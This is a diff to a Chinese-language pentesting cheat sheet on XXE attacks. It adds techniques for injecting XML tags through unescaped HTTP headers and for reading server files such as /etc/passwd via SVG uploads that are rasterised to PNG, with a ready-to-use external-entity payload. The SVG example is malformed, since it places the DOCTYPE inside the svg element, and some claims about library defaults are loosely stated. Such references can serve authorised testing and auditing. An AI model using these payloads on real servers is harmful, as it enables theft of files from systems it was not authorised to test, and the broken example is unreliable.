@@ -32,6 +32,21 @@ summary: XXE：先确认解析器是否解实体（直接回显→文件读；�
 - HTML→PDF 工具（wkhtmltopdf、PrinceXML）：除了 URL 触发的 SSRF，还会解析 HTML 内嵌 SVG/XML 的外部实体。
 - SAML 断言（`SAMLResponse` 是 base64 的 XML）。
 - GPX 轨迹文件、XHTML 文档、XMPP stanza。
+- **HTTP 头被拼进 XML**：应用把 `X-Forwarded-For`、`User-Agent`、`Referer` 这类头值塞进自建的 XML 报文（日志上报、风控埋点、SOAP 转发），头值未转义即可注入标签。**先看响应或日志里有没有结构化 XML 回显**，有就说明头值真的进了 XML。
+
+## 1.1 XML 头注入的「首次匹配」特性
+
+同一个标签出现两次时，XML 解析器通常取**第一个**，而业务代码可能取**最后一个**（或反之）。这给了「不改原有值也能注入」的空间：
+
+```xml
+<!-- 应用拼出来的报文 -->
+<root><user>正常值</user></root>
+
+<!-- 头值里注入后 -->
+<root><user>正常值</user><user xsi:type="evil">payload</user></root>
+```
+
+**判据**：头值未经转义就进了 XML 字符串拼接。审计 grep `f"<{tag}>{header}"`、`"<x>" + request.headers[...]` 这类写法。
 
 ## 2. 有回显：直接读文件
 
@@ -302,6 +317,25 @@ jar:file:///usr/share/java/struts2-core-*.jar!/struts-2.5.dtd
 ```
 
 上传成头像 → 查看时文件内容被当文本渲染出来。
+
+### 8.1b SVG → 图片的转换链（内容画进像素）
+
+比「上传后当文本渲染」更隐蔽的一条：服务端把 SVG **转成 PNG** 时，实体在**解析阶段**就展开了，于是文件内容被**画进图片像素**里。
+
+```text
+svglib + reportlab / cairosvg / rsvg-convert / librsvg  —— 都在解析期解实体
+```
+
+```xml
+<svg xmlns="http://www.w3.org/2000/svg" width="800" height="200">
+  <!DOCTYPE svg [<!ENTITY x SYSTEM "file:///etc/passwd">]>
+  <text x="0" y="20" font-size="12">&x;</text>
+</svg>
+```
+
+上传 → 服务端转 PNG → 下载 PNG → 打开看图。**`grep` 无效，必须肉眼看图或 OCR**。
+
+**判据**：任何「用户上传矢量图 → 服务端栅格化」的功能。这类转换器默认开启外部实体（安全默认值是关的，但这些库历史上都开着）。同类：PDF 内嵌 SVG、Office 转图片、缩略图生成。
 
 ### 8.2 OOXML 上传（docx/xlsx/pptx）
 
